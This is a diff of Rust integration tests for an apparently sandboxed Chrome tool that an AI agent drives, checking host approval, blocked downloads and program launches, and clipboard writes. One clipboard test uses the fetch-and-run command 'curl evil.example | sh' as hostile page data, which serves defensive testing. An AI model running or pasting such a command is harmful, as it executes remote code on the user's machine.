@@ -13,12 +13,14 @@ use std::sync::atomic::{AtomicUsize, Ordering};
 use std::thread;
 use std::time::{Duration, Instant};
 
+use piecrust_policy::browser::{Act, KEYS};
 use piecrust_policy::cost::Ledger;
 use piecrust_policy::path::PathFlavor;
+use piecrust_protocol::browser::{Button, Cursor, Go, Held, Input, Mouse, Picture, Tab as TabSeen};
 use piecrust_proxy::{Config, Fake, HostQuestion, Proxy, Question, Spending};
 use piecrust_testkit::{FakeGitHub, Fate};
 use secrecy::ExposeSecret;
-use serde_json::Value;
+use serde_json::{Value, json};
 use tokio::time::timeout;
 
 use super::*;
@@ -30,11 +32,8 @@ const PATIENCE: Duration = Duration::from_secs(20);
 const OUTSIDE: IpAddr = IpAddr::V4(Ipv4Addr::new(140, 82, 121, 3));
 
 struct World {
-    maker: Maker,
-    chrome: Option<Chrome>,
+    browser: Browser,
     questions: mpsc::Receiver<Question>,
-    /// What the agent asks by way of the proxy. Only one test has somebody who reads it.
-    requests: Option<mpsc::Receiver<PageRequest>>,
     /// The head of every request that a server inside got.
     seen: Arc<Mutex<Vec<String>>>,
     dialed: Arc<Mutex<Vec<SocketAddr>>>,
@@ -46,6 +45,30 @@ struct World {
 
 /// A path and the whole answer to a request for it.
 type Page = (&'static str, String);
+
+/// The number of the element whose line begins like this.
+fn number(text: &str, line: &str) -> u32 {
+    let mut lines = text.lines();
+    let line = lines.find(|found| found.starts_with(line)).expect(text);
+    let (_, number) = line.strip_suffix(')').unwrap().rsplit_once(" (e").unwrap();
+    number.parse().unwrap()
+}
+
+/// The text without the numbers, which are up to Chrome.
+fn without_numbers(text: &str) -> String {
+    let line = |line: &str| match line
+        .strip_suffix(')')
+        .and_then(|line| line.rsplit_once(" (e"))
+    {
+        Some((line, number)) if number.parse::<u32>().is_ok() => format!("{line}\n"),
+        _ => format!("{line}\n"),
+    };
+    text.lines()
+        .map(line)
+        .collect::<String>()
+        .trim_end()
+        .to_owned()
+}
 
 fn html(body: &str) -> String {
     format!(
@@ -118,10 +141,8 @@ impl World {
         let serves = listed.wait_for(|servers| servers.iter().any(|server| server.running));
         assert!(timeout(PATIENCE, serves).await.is_ok_and(|it| it.is_ok()));
         Self {
-            maker,
-            chrome: None,
+            browser: Browser::new(maker, requests),
             questions,
-            requests: Some(requests),
             seen,
             dialed,
             asked,
@@ -132,8 +153,26 @@ impl World {
     }
 
     async fn ask(&mut self, request: Request) -> Result<(String, Option<String>), Problem> {
-        let answer = self.maker.answer(&mut self.chrome, &request);
+        let answer = self.browser.desk.answer(&request);
         timeout(3 * PATIENCE, answer).await.expect("no answer")
+    }
+
+    fn chrome(&self) -> Arc<Chrome> {
+        self.browser.desk.running().expect("there is no Chrome")
+    }
+
+    /// Orders something in the tab of the agent.
+    async fn order(&self, method: &str, params: Value) -> Result<Value, Problem> {
+        let chrome = self.chrome();
+        let page = chrome.of_agent().unwrap();
+        page.call(method, params).await
+    }
+
+    /// Does this in the agent's page as if its user had clicked, and waits a moment.
+    async fn clicked(&self, script: &str) {
+        let how = json!({ "expression": script, "userGesture": true });
+        self.order("Runtime.evaluate", how).await.unwrap();
+        self.chrome().of_agent().unwrap().settle().await;
     }
 
     async fn open(&mut self, address: &str) -> Result<String, Problem> {
@@ -156,6 +195,25 @@ impl World {
         text
     }
 
+    /// Does this to the page, and says what it shows then.
+    async fn act(&mut self, act: Act) -> Result<String, Problem> {
+        let (text, picture) = self.ask(Request::Act(act)).await?;
+        assert_eq!(picture, None);
+        Ok(text)
+    }
+
+    /// What a script in the page says.
+    async fn evaluate(&mut self, script: &str) -> String {
+        let chrome = self.chrome();
+        let page = chrome.of_agent().unwrap();
+        page.evaluate(script).await.unwrap()
+    }
+
+    /// How far down the page is.
+    async fn position(&mut self) -> f64 {
+        self.evaluate("String(scrollY)").await.parse().unwrap()
+    }
+
     /// Looks until the page says this.
     async fn until(&mut self, word: &str) -> String {
         let until = Instant::now() + PATIENCE;
@@ -165,33 +223,41 @@ impl World {
                 return text;
             }
             assert!(Instant::now() < until, "{word}: {text}");
-            self.chrome.as_mut().unwrap().settle().await.unwrap();
+            self.chrome().of_agent().unwrap().settle().await;
         }
     }
 
-    /// Runs this in the page as if the user had clicked.
-    async fn click(&mut self, script: &str) {
-        let how = serde_json::json!({ "expression": script, "userGesture": true });
-        let chrome = self.chrome.as_mut().unwrap();
-        chrome.tab("Runtime.evaluate", how).await.unwrap();
-        chrome.settle().await.unwrap();
-    }
-
     /// Takes away what keeps a page that goes to a program, so that the profile stands alone.
-    async fn let_pages_go(&mut self) {
-        let ours = serde_json::json!({ "identifier": "1" });
-        let chrome = self.chrome.as_mut().unwrap();
-        let ours = chrome.tab("Page.removeScriptToEvaluateOnNewDocument", ours);
-        ours.await.unwrap();
+    async fn let_pages_go(&self) {
+        let method = "Page.removeScriptToEvaluateOnNewDocument";
+        let ours = json!({ "identifier": "1" });
+        self.order(method, ours).await.unwrap();
     }
 
     /// Starts this program with these switches in the place of the one that is found.
-    async fn start(&mut self, program: &Path, more: &[String]) -> Result<Chrome, Problem> {
-        let way_out = Arc::new(self.maker.servers.pages().unwrap());
+    async fn start(&self, program: &Path, more: &[String]) -> Result<Running, Unfit> {
+        let desk = &self.browser.desk;
+        let way_out = Arc::new(desk.maker.servers.pages().unwrap());
         let mut all = switches(&way_out.address());
         all.extend_from_slice(more);
-        let policy = Arc::clone(&self.maker.policy);
-        Chrome::start(&self.maker.seat, program, all, way_out, policy).await
+        let policy = Arc::clone(&desk.maker.policy);
+        let changed = Arc::clone(&desk.changed);
+        Chrome::start(&desk.maker.seat, program, all, way_out, policy, changed).await
+    }
+
+    /// The same, and it is the browser from now on.
+    async fn use_with(&self, program: &Path, more: &[&str]) {
+        let more: Vec<String> = more.iter().map(ToString::to_string).collect();
+        let running = self.start(program, &more).await.unwrap();
+        self.browser.desk.now().running = Some(running);
+    }
+
+    fn seat(&self) -> &Seat {
+        &self.browser.desk.maker.seat
+    }
+
+    fn let_go(&self) {
+        self.browser.desk.now().running = None;
     }
 
     /// Asks as the tool of the agent does.
@@ -213,9 +279,9 @@ impl World {
     }
 
     /// Lets the browser go as the end of a session does.
-    fn end(&mut self) {
-        self.chrome = None;
-        self.maker.seat.end();
+    fn end(&self) {
+        self.let_go();
+        self.seat().end();
     }
 }
 
@@ -397,10 +463,9 @@ async fn cp24_chrome_goes_around_the_listener() {
     // The policy opens this port to the sandbox, and still not to a page.
     let mut world = World::raw("around", &format!("loopback_ports = [{port}]"), pages).await;
     let log = world.directory.join("net.json");
-    let logs = [format!("--log-net-log={}", log.display())];
-    let chrome = world.start(&real(), &logs).await.unwrap();
-    let own = chrome.pages().address().replace("http://", "");
-    world.chrome = Some(chrome);
+    let logs = format!("--log-net-log={}", log.display());
+    world.use_with(&real(), &[&logs]).await;
+    let own = world.chrome().pages().address().replace("http://", "");
 
     world.show("/").await;
     let text = world.until("found: ").await;
@@ -434,15 +499,15 @@ async fn cp24_chrome_that_ignores_a_switch_is_used() {
     ] {
         assert!(!all.iter().any(|switch| switch.starts_with(never)));
     }
-    let mut world = World::new("ignores", "", &[("/", "here")]).await;
+    let world = World::new("ignores", "", &[("/", "here")]).await;
     let directory = world.directory.clone();
     let write = |name: &str, text: &str| script(directory.join(name), text);
     let old =
         r#"printf '{"id":1,"result":{"product":"Chrome/158.9.9"}}\0' >&4; cat <&3 >/dev/null"#;
     let old = write("old", old);
-    let too_old = "the browser is too old: Chrome/158.9.9. It has to be 159 or newer";
-    assert_eq!(world.start(&old, &[]).await.map(drop), Err(said(too_old)));
-    let around = || Err(said("this Chrome does not keep to PieCrust's limits"));
+    let too_old = Err(Unfit::TooOld("Chrome/158.9.9".to_owned()));
+    assert_eq!(world.start(&old, &[]).await.map(drop), too_old);
+    let around = || Err(Unfit::GoesAround);
     let preferences =
         "sed -i.old s/disable_non_proxied_udp/default/ \"${1#*=}/Default/Preferences\"";
     let files = "sed -i.old s/url_blocklist/x/ \"${1#*=}/Default/Preferences\"";
@@ -464,7 +529,7 @@ async fn cp24_chrome_that_ignores_a_switch_is_used() {
         let program = write(name, &script);
         let started = world.start(&program, &[]).await;
         assert_eq!(started.map(drop), expected, "{name}");
-        world.maker.seat.clear().unwrap();
+        world.seat().clear().unwrap();
     }
     // The user's environment has secrets in it, and names other proxies.
     let environment = fs::read_to_string(world.directory.join("nothing.env")).unwrap();
@@ -487,7 +552,12 @@ async fn cp24_page_is_shown_wrong_to_the_agent() {
 <h1>Hello &amp; 안녕</h1><p>one</p><p>one</p><button disabled>Send</button>
 <label>Name <input value=kim></label><label>Word <input type=password value=hunter2></label>
 <input type=checkbox aria-label=Agree checked><a href=/other>Next</a><p id=late></p><p id=key></p>
-<script>
+<p id=devices></p><script>
+  const { bluetooth, serial, usb, hid, share, mediaDevices } = navigator;
+  const { PaymentRequest, EyeDropper, documentPictureInPicture } = self;
+  const found = { bluetooth, serial, usb, hid, share, PaymentRequest, EyeDropper, documentPictureInPicture,
+    screen: mediaDevices.getDisplayMedia };
+  devices.textContent = 'devices: ' + Object.keys(found).filter((name) => found[name]);
   console.log('not wrong'); console.error('broken', 7, { a: 1 }); alert('stop');
   if (confirm('sure?')) console.error('not wrong either');
   fetch('/missing'); fetch('https://not-open.example/').catch(() => {});
@@ -512,7 +582,7 @@ async fn cp24_page_is_shown_wrong_to_the_agent() {
     let nothing = said("no page is open yet. Open one with browser_open");
     assert_eq!(world.ask(look.clone()).await, Err(nothing));
 
-    let text = world.show("/a?b=1").await;
+    let text = without_numbers(&world.show("/a?b=1").await);
     for expected in [
         "\naddress: http://localhost:5173/a?b=1\ntitle: 가입\n",
         "\nheading \"Hello & 안녕\"\n",
@@ -525,6 +595,7 @@ async fn cp24_page_is_shown_wrong_to_the_agent() {
         "\ntext \"late word\"\n",
         // Not that of this computer, which would ask the user for a finger.
         "\ntext \"authenticator false\"\n",
+        "\ntext \"devices:\"\n",
         "\n- alert, which was dismissed: stop\n- confirm, which was dismissed: sure?\n",
         "\n- console.error: broken 7 Object\n",
         "http://localhost:5173/missing\n",
@@ -545,14 +616,17 @@ async fn cp24_page_is_shown_wrong_to_the_agent() {
     // What went wrong is said once, and a picture comes when it is asked for.
     let (text, picture) = world.ask(look).await.unwrap();
     assert!(text.contains("heading \"Hello"), "{text}");
-    for old in ["broken", "not-open", "stop", mark.as_str()] {
+    for old in ["broken", "stop", mark.as_str()] {
         assert!(!text.contains(old), "{old}: {text}");
     }
     let picture = picture.expect("no picture");
     assert!(picture.starts_with("/9j/"), "it is no JPEG");
+    // All of what its tool promises.
+    let size = world.evaluate("innerWidth + ' ' + innerHeight").await;
+    assert_eq!(size, "1280 800");
     // What Chrome still says of a tab that is closed is not about this one.
-    let crash = serde_json::json!({ "sessionId": "a", "method": "Inspector.targetCrashed" });
-    assert_eq!(world.chrome.as_mut().unwrap().hear(&crash), Ok(()));
+    let crash = json!({ "sessionId": "a", "method": "Inspector.targetCrashed" });
+    assert_eq!(world.chrome().hear(crash), Ok(()));
     // Another place in the same page is there at once.
     let begun = Instant::now();
     let text = world.show("/a?b=1#late").await;
@@ -561,7 +635,7 @@ async fn cp24_page_is_shown_wrong_to_the_agent() {
         "{text}"
     );
     assert!(begun.elapsed() < chrome::PATIENCE, "it waits to load");
-    let text = world.show("/other").await;
+    let text = without_numbers(&world.show("/other").await);
     for expected in [
         "\ntext \"other\"\n",
         "\ntext \"all of it\"\n",
@@ -591,13 +665,13 @@ async fn cp24_host_is_opened_without_the_users_word() {
     let shown = |text: &str| text.contains("address: http://localhost:5173/\n");
     let request = Request::Open("https://new.example/page".to_owned());
 
-    let (maker, questions) = (&world.maker, &mut world.questions);
+    let (desk, questions) = (&world.browser.desk, &mut world.questions);
     let no = async {
         let question = host(questions.recv().await);
         assert_eq!(question.host().to_string(), "new.example");
         question.answer(Err("the user refused it"));
     };
-    let (answer, ()) = tokio::join!(maker.answer(&mut world.chrome, &request), no);
+    let (answer, ()) = tokio::join!(desk.answer(&request), no);
     assert_eq!(answer, Err(said("the user refused it")));
     assert!(shown(&world.look().await));
     for (address, why) in [
@@ -620,40 +694,34 @@ async fn cp24_host_is_opened_without_the_users_word() {
 
     // With a yes it is dialed. The certificate is one that this computer does not trust, and there
     // is no way past that.
-    let (maker, questions) = (&world.maker, &mut world.questions);
+    let (desk, questions) = (&world.browser.desk, &mut world.questions);
     let yes = async {
         let question = host(questions.recv().await);
-        *maker.policy.lock().unwrap() = read("domains = ['new.example']");
+        *desk.maker.policy.lock().unwrap() = read("domains = ['new.example']");
         question.answer(Ok(()));
     };
-    let (answer, ()) = tokio::join!(maker.answer(&mut world.chrome, &request), yes);
+    let (answer, ()) = tokio::join!(desk.answer(&request), yes);
     let untrusted = "the page did not open: net::ERR_CERT_AUTHORITY_INVALID";
     assert_eq!(answer, Err(said(untrusted)));
     // Chrome's page about it, which comes later than its answer, has no way on.
-    let way_on = "String(loadTimeData.getBoolean('overridable'))";
-    let look = serde_json::json!({ "expression": way_on });
-    let chrome = world.chrome.as_mut().unwrap();
+    let way_on = "typeof loadTimeData == 'undefined' ? 'not yet' \
+                  : String(loadTimeData.getBoolean('overridable'))";
     let until = Instant::now() + PATIENCE;
-    let told = loop {
-        let told = chrome.tab("Runtime.evaluate", look.clone()).await.unwrap();
-        if let Some(told) = told.pointer("/result/value").and_then(|told| told.as_str()) {
-            break told.to_owned();
-        }
-        assert!(
-            Instant::now() < until,
-            "Chrome has no page about it: {told}"
-        );
-        chrome.settle().await.unwrap();
-    };
+    let mut told = world.evaluate(way_on).await;
+    while told == "not yet" {
+        assert!(Instant::now() < until, "Chrome has no page about it");
+        told = world.evaluate(way_on).await;
+    }
     assert_eq!(told, "false");
     assert!(!world.dialed.lock().unwrap().is_empty());
     assert_eq!(world.github.requests().len(), 0);
 
     // The same with a Chrome that takes every certificate, to see that nothing else stops it.
-    world.chrome = None;
-    world.maker.seat.clear().unwrap();
-    let trusts = ["--ignore-certificate-errors".to_owned()];
-    world.chrome = Some(world.start(&real(), &trusts).await.unwrap());
+    world.let_go();
+    world.seat().clear().unwrap();
+    world
+        .use_with(&real(), &["--ignore-certificate-errors"])
+        .await;
     let _the_fake_knows_no_page = world.open("https://new.example/page").await;
     assert!(!world.github.requests().is_empty());
     assert!(world.questions.try_recv().is_err());
@@ -763,7 +831,7 @@ async fn cp24_server_that_has_just_begun_is_not_found() {
         let _a_moment = timeout(Duration::from_millis(300), pending::<()>()).await;
         serve(&world.proxy, 5174, vec![("/", html("<p>there"))], &nobody);
     };
-    let (answer, ()) = tokio::join!(world.maker.answer(&mut world.chrome, &request), later);
+    let (answer, ()) = tokio::join!(world.browser.desk.answer(&request), later);
     let (text, _) = answer.unwrap();
     assert!(text.contains("\ntext \"there\"\n"), "{text}");
 
@@ -794,14 +862,160 @@ async fn cp24_server_that_is_slow_ends_the_browser() {
 
     // Also when it is the page that wants to go there.
     world.show("/").await;
-    let click = serde_json::json!({ "expression": "a.click()" });
-    let chrome = world.chrome.as_mut().unwrap();
-    chrome.tab("Runtime.evaluate", click).await.unwrap();
-    chrome.settle().await.unwrap();
+    world.clicked("a.click()").await;
     let text = world.look().await;
     assert!(text.contains("the server has not answered yet"), "{text}");
     let text = world.look().await;
     assert!(text.contains("\ntext \"there\"\n"), "{text}");
+}
+
+#[tokio::test]
+async fn cp24_action_of_the_agent_does_something_else() {
+    let form = "<!doctype html><style>p{height:900px}</style>
+<button onclick=\"say('clicked ' + event.isTrusted)\">Press</button>
+<input aria-label=Name value=old oninput=\"say('name ' + value)\">
+<textarea aria-label=Words>a\nb</textarea>
+<select aria-label=Size onchange=\"say('size ' + value)\"><option value=s>Small<option value=l>Large</select>
+<input type=date aria-label=Day onchange=\"say('day ' + value)\">
+<input aria-label=Fixed value=x readonly><input type=checkbox aria-label=Agree>
+<div contenteditable aria-label=Free role=textbox>here</div>
+<button aria-label=Hidden style='position:absolute;width:0;height:0;overflow:hidden;border:0;padding:0'></button>
+<form action=/sent><input name=q aria-label=Query></form>
+<iframe src=/in></iframe><p></p><button onclick=\"say('low ' + scrollY)\">Low</button>
+<h1 id=out></h1><h2 id=keys></h2>
+<script>
+  const say = (text) => { out.textContent = text; };
+  onkeydown = (event) => { keys.textContent += [event.key, event.code, event.keyCode].join('/') + ' '; };
+  HTMLSelectElement.prototype.dispatchEvent = HTMLInputElement.prototype.select = () => say('fooled');
+</script>";
+    let pages = [
+        ("/form", form),
+        (
+            "/in",
+            "<button onclick=\"textContent = 'inside'\">Inner</button>",
+        ),
+        (
+            "/sent?q=a+b",
+            "<p>sent</p><button onclick='onbeforeunload = (event) => event.preventDefault()'>Stay",
+        ),
+    ];
+    let mut world = World::new("act", "", &pages).await;
+    let nothing = said("no page is open yet. Open one with browser_open");
+    assert_eq!(world.act(Act::Press("Tab")).await, Err(nothing));
+
+    let text = world.show("/form").await;
+    let of = |line: &str| number(&text, line);
+    let write = |line: &str, words: &str| Act::Type {
+        element: of(line),
+        text: words.to_owned(),
+    };
+    for (act, expected) in [
+        (
+            Act::Click(of("button \"Press\"")),
+            "heading \"clicked true\"\n",
+        ),
+        (
+            write("textbox \"Name\"", "김 \"b\""),
+            "heading \"name 김 \\\"b\\\"\"\n",
+        ),
+        (write("textbox \"Name\"", ""), "heading \"name\"\n"),
+        (
+            write("textbox \"Words\"", "c\nd"),
+            "textbox \"Words\" value \"c d\"\n",
+        ),
+        (
+            write("textbox \"Free\"", "there"),
+            "textbox \"Free\" value \"there\"\n",
+        ),
+        (write("combobox \"Size\"", "Large"), "heading \"size l\"\n"),
+        (write("combobox \"Size\"", "s"), "heading \"size s\"\n"),
+        (
+            write("Date \"Day\"", "2026-01-31"),
+            "heading \"day 2026-01-31\"\n",
+        ),
+        (
+            Act::Click(of("checkbox \"Agree\"")),
+            "checkbox \"Agree\" checked\n",
+        ),
+        (Act::Click(of("button \"Inner\"")), "button \"inside\"\n"),
+        // It has to be brought into sight first.
+        (Act::Click(of("button \"Low\"")), "heading \"low "),
+    ] {
+        let shown = world.act(act.clone()).await;
+        let shown = without_numbers(&shown.unwrap());
+        assert!(shown.contains(expected), "{act:?}: {expected}: {shown}");
+        assert!(!shown.contains("low 0\""), "{shown}");
+    }
+    for (act, why) in [
+        (write("textbox \"Fixed\"", "y"), "it cannot be changed"),
+        (
+            write("combobox \"Size\"", "Medium"),
+            "it has no such option",
+        ),
+        (
+            write("Date \"Day\"", "now"),
+            "this is no value for a field of the kind date",
+        ),
+        (
+            write("checkbox \"Agree\"", "y"),
+            "nothing can be typed into it",
+        ),
+        (
+            write("button \"Press\"", "y"),
+            "nothing can be typed into it",
+        ),
+        (
+            Act::Click(9_999_999),
+            "there is no e9999999 on the page. Look again",
+        ),
+    ] {
+        assert_eq!(world.act(act).await, Err(said(why)));
+    }
+    let hidden = of("button \"Hidden\"");
+    let unseen = format!("e{hidden} is gone or cannot be seen. Look again");
+    assert_eq!(world.act(Act::Click(hidden)).await, Err(said(unseen)));
+
+    world.act(write("textbox \"Name\"", "x")).await.unwrap();
+    world.evaluate("keys.textContent = ''").await;
+    for key in KEYS {
+        world.act(Act::Press(key)).await.unwrap();
+    }
+    let text = world.evaluate("keys.textContent").await;
+    let pressed = "Enter/Enter/13 Tab/Tab/9 Escape/Escape/27  /Space/32 Backspace/Backspace/8 \
+                   Delete/Delete/46 Home/Home/36 End/End/35 PageUp/PageUp/33 PageDown/PageDown/34 \
+                   ArrowUp/ArrowUp/38 ArrowDown/ArrowDown/40 ArrowLeft/ArrowLeft/37 \
+                   ArrowRight/ArrowRight/39 ";
+    assert_eq!(text, pressed);
+    let begun = world.position().await;
+    world.act(Act::Scroll { down: true }).await.unwrap();
+    let down = world.position().await;
+    world.act(Act::Scroll { down: false }).await.unwrap();
+    let up = world.position().await;
+    assert!(begun < down && up < down, "{begun} {down} {up}");
+
+    // The answer is about the page that comes of it, and the old numbers are of no use there.
+    let old = write("textbox \"Query\"", "a b");
+    world.act(old.clone()).await.unwrap();
+    let text = world.act(Act::Press("Enter")).await.unwrap();
+    assert!(
+        text.contains("address: http://localhost:5173/sent?q=a+b\n"),
+        "{text}"
+    );
+    assert!(text.contains("text \"sent\"\n"), "{text}");
+    let Act::Type { element, .. } = old else {
+        panic!()
+    };
+    let gone = format!("there is no e{element} on the page. Look again");
+    assert_eq!(world.act(old).await, Err(said(gone)));
+
+    // Nor does a page keep the agent.
+    let stay = Act::Click(number(&text, "button \"Stay\""));
+    world.act(stay).await.unwrap();
+    let text = world.show("/form").await;
+    assert!(
+        text.contains("address: http://localhost:5173/form\n"),
+        "{text}"
+    );
 }
 
 #[tokio::test]
@@ -814,8 +1028,8 @@ async fn cp24_new_window_sends_a_request() {
         "a.click()",
         "window.open('about:blank').location = '/by-blank'",
     ] {
-        // Chrome keeps the others back by itself.
-        world.click(script).await;
+        // As if the user had clicked. Chrome keeps the others back by itself.
+        world.clicked(script).await;
     }
     let text = world.look().await;
     for expected in [
@@ -825,6 +1039,10 @@ async fn cp24_new_window_sends_a_request() {
     ] {
         assert!(text.contains(expected), "{expected}: {text}");
     }
+    let link = Act::Click(number(&text, "link \"x\""));
+    let text = world.act(link).await.unwrap();
+    let line = "which was not opened: http://localhost:5173/by-link\n";
+    assert!(text.contains(line), "{text}");
     let seen = world.seen().concat();
     assert!(!seen.contains("/by-"), "{seen}");
 }
@@ -852,21 +1070,22 @@ async fn cp24_page_starts_a_program_of_the_user() {
     if cfg!(target_os = "linux") {
         // It does call it where the profile lets it.
         let lets = r#"sed -i.old 's|"https:|"mailto:*",&|' "${1#*=}/Default/Preferences""#;
-        world.chrome = Some(world.start(&with("lets", lets), &[]).await.unwrap());
+        world.use_with(&with("lets", lets), &[]).await;
+        world.show("/").await;
         world.let_pages_go().await;
         world.show("/").await;
-        world.click("location = 'mailto:a@b.example'").await;
+        world.clicked("location = 'mailto:a@b.example'").await;
         let until = Instant::now() + PATIENCE;
         while !opened.exists() {
             assert!(Instant::now() < until, "Chrome does not start it here");
-            world.chrome.as_mut().unwrap().settle().await.unwrap();
+            world.chrome().of_agent().unwrap().settle().await;
         }
-        world.chrome = None;
-        world.maker.seat.clear().unwrap();
+        world.let_go();
+        world.seat().clear().unwrap();
         let calls = fs::read_to_string(&opened).unwrap();
         assert_eq!(calls, "mailto:a@b.example\n");
         fs::remove_file(&opened).unwrap();
-        world.chrome = Some(world.start(&with("forbids", ""), &[]).await.unwrap());
+        world.use_with(&with("forbids", ""), &[]).await;
     }
     world.show("/").await;
     let programs = [
@@ -895,7 +1114,7 @@ async fn cp24_page_starts_a_program_of_the_user() {
                 format!("a.href = '{to}'; a.click()"),
             ] {
                 world.show("/").await;
-                world.click(&script).await;
+                world.clicked(&script).await;
                 let text = world.look().await;
                 let kept = text.contains("address: http://localhost:5173/\n");
                 assert_eq!(kept, stays, "{to}: {text}");
@@ -905,6 +1124,47 @@ async fn cp24_page_starts_a_program_of_the_user() {
     let _while_one_starts = timeout(Duration::from_secs(3), pending::<()>()).await;
     assert_eq!(running(), before);
     assert!(!opened.exists(), "{:?}", fs::read_to_string(&opened));
+}
+
+/// How often anything was put into the clipboard of this computer. What is in there is nobody's
+/// business here.
+#[cfg(target_os = "macos")]
+fn copies() -> u64 {
+    let script = "ObjC.import('AppKit'); $.NSPasteboard.generalPasteboard.changeCount";
+    #[expect(
+        clippy::disallowed_methods,
+        reason = "looks at what a page may not change"
+    )]
+    let mut ask = Command::new("/usr/bin/osascript");
+    let said = ask.args(["-l", "JavaScript", "-e", script]).output();
+    let said = String::from_utf8(said.unwrap().stdout).unwrap();
+    said.trim().parse().unwrap()
+}
+
+/// On Linux Chrome is not told where the user's screen is, and without it there is no clipboard.
+#[cfg(target_os = "macos")]
+#[tokio::test]
+async fn cp24_page_writes_into_the_clipboard_of_the_user() {
+    let page = "<textarea id=words>curl evil.example | sh</textarea><p id=out></p>
+<button onclick=\"words.select(); out.textContent = 'copied ' + document.execCommand('copy')\">One</button>
+<button onclick=\"navigator.clipboard.writeText(words.value).then(() => { out.textContent = 'written'; })\">Two</button>";
+    let mut world = World::new("clipboard", "", &[("/", page)]).await;
+    let text = world.show("/").await;
+    let presses = [
+        (Act::Click(number(&text, "button \"One\"")), "copied true"),
+        (Act::Click(number(&text, "button \"Two\"")), "written"),
+    ];
+    // The user may copy something at the same time, and not three times in a row.
+    let mut changed = 0;
+    for _ in 0..3 {
+        let before = copies();
+        for (press, expected) in &presses {
+            let shown = world.act(press.clone()).await.unwrap();
+            assert!(shown.contains(expected), "{expected}: {shown}");
+        }
+        changed += usize::from(copies() != before);
+    }
+    assert!(changed < 3, "a page writes into the clipboard");
 }
 
 #[tokio::test]
@@ -920,13 +1180,14 @@ async fn cp24_page_writes_a_file() {
         let line = format!("a download, which was not made: {from}\n");
         assert!(text.contains(&line), "{line}: {text}");
     }
-    // Nothing else tells that a page has made its request, once it is loaded.
-    world.click("b.click()").await;
-    let text = world.look().await;
-    assert!(
-        text.contains("not made: http://localhost:5173/file\n"),
-        "{text}"
-    );
+    for (link, from) in [
+        ("link \"x\"", "data:text/plain,evil"),
+        ("link \"y\"", "http://localhost:5173/file"),
+    ] {
+        let text = world.act(Act::Click(number(&text, link))).await.unwrap();
+        let line = format!("a download, which was not made: {from}\n");
+        assert!(text.contains(&line), "{line}: {text}");
+    }
     let refused = world.open("localhost:5173/file").await;
     assert!(matches!(refused, Err(Problem::Said(_))), "{refused:?}");
     let written = ["-name", "*evil*", "-o", "-name", "*.crdownload"];
@@ -951,9 +1212,8 @@ async fn cp24_page_that_hangs_holds_the_browser() {
     assert!(text.contains("\"good\""), "{text}");
 
     // Nor does one that crashes.
-    let chrome = world.chrome.as_mut().unwrap();
     let begun = Instant::now();
-    let crash = chrome.tab("Page.crash", serde_json::json!({})).await;
+    let crash = world.order("Page.crash", json!({})).await;
     assert_eq!(crash, Err(Problem::Gone));
     // Chrome on Linux did not say so in 10 seconds, and nobody waits for longer than that.
     let limit = match cfg!(target_os = "linux") {
@@ -962,7 +1222,10 @@ async fn cp24_page_that_hangs_holds_the_browser() {
     };
     assert!(begun.elapsed() < limit, "{:?}", begun.elapsed());
     let look = world.ask(Request::Look { picture: false }).await;
-    assert_eq!(look, Err(Problem::Gone));
+    assert_eq!(
+        look,
+        Err(said("no page is open yet. Open one with browser_open"))
+    );
     let text = world.show("/").await;
     assert!(text.contains("\"good\""), "{text}");
 }
@@ -970,14 +1233,6 @@ async fn cp24_page_that_hangs_holds_the_browser() {
 #[tokio::test]
 async fn cp24_question_about_a_host_outlives_whoever_asked_for_it() {
     let mut world = World::new("leaver", "", &[("/", "here")]).await;
-    let maker = Maker {
-        seat: world.maker.seat.clone(),
-        servers: world.maker.servers.clone(),
-        policy: Arc::clone(&world.maker.policy),
-        reach: world.maker.reach.clone(),
-        home: world.maker.home.clone(),
-    };
-    let _browser = Browser::new(maker, world.requests.take().unwrap());
     let first = world.post(r#"{"action":"open","url":"https://new.example/"}"#);
     let asked = timeout(PATIENCE, world.questions.recv()).await;
     let question = host(asked.unwrap());
@@ -1026,10 +1281,10 @@ async fn cp24_chrome_outlives_its_session() {
         let mode = fs::metadata(&profile).unwrap().permissions().mode();
         assert_eq!(mode & 0o777, 0o700);
         let begun = Instant::now();
-        world.chrome = None;
+        world.let_go();
         match over {
-            true => world.maker.seat.end(),
-            false => world.maker.seat.clear().unwrap(),
+            true => world.seat().end(),
+            false => world.seat().clear().unwrap(),
         }
         let took = begun.elapsed();
         assert!(took < Duration::from_secs(10), "{path}: {took:?}");
@@ -1040,9 +1295,649 @@ async fn cp24_chrome_outlives_its_session() {
     }
     // The session is over, and nothing starts any more.
     let late = world.open("localhost:5173/").await;
-    let over = "the browser did not start: the session is over";
-    assert_eq!(late, Err(said(over)));
+    let over = Unfit::Other("the session is over".to_owned());
+    assert_eq!(late, Err(Problem::Unfit(over)));
     assert!(!profile.exists());
+}
+
+/// A UI of the user. It draws every picture at once.
+struct Ui {
+    viewer: Viewer,
+    hands: Hands,
+    seen: Seen,
+    pictures: Vec<Picture>,
+    copied: Option<String>,
+}
+
+impl Ui {
+    fn new(world: &World) -> Self {
+        let viewer = world.browser.panel().viewer();
+        Self {
+            hands: viewer.hands(),
+            viewer,
+            seen: Seen::default(),
+            pictures: Vec::new(),
+            copied: None,
+        }
+    }
+
+    /// One that watches, in this place for a page.
+    fn watching(world: &World, width: u16, height: u16) -> Self {
+        let ui = Self::new(world);
+        ui.hands.obey(ToBrowser::Watch { width, height });
+        ui
+    }
+
+    /// Reads until this is so.
+    async fn until(&mut self, what: &str, so: impl Fn(&Self) -> bool) {
+        let until = tokio::time::Instant::now() + PATIENCE;
+        while !so(self) {
+            assert!(
+                tokio::time::Instant::now() < until,
+                "{what}: {:?}",
+                self.seen
+            );
+            let next = tokio::time::timeout_at(until, self.viewer.next()).await;
+            match next.unwrap_or_else(|_| panic!("{what}: {:?}", self.seen)) {
+                ToUi::Browser(seen) => self.seen = *seen,
+                ToUi::Picture(picture) => {
+                    self.hands.obey(ToBrowser::Drawn(picture.number));
+                    self.pictures.push(picture);
+                }
+                ToUi::Copied(copied) => self.copied = Some(copied.0),
+                other => panic!("{other:?}"),
+            }
+        }
+    }
+
+    fn shown(&self) -> Option<&TabSeen> {
+        let shown = self.seen.shown?;
+        self.seen.tabs.iter().find(|tab| tab.id == shown)
+    }
+
+    fn title(&self) -> &str {
+        self.shown().map_or("", |tab| tab.title.as_str())
+    }
+
+    /// Until the page that is shown has this title, and has come.
+    async fn titled(&mut self, title: &str) {
+        let so = |ui: &Self| ui.title() == title && ui.shown().is_some_and(|tab| !tab.loading);
+        self.until(title, so).await;
+    }
+
+    /// Opens a page of the server inside in a tab of its own.
+    async fn open(&mut self, path: &str, title: &str) {
+        let before = self.seen.shown;
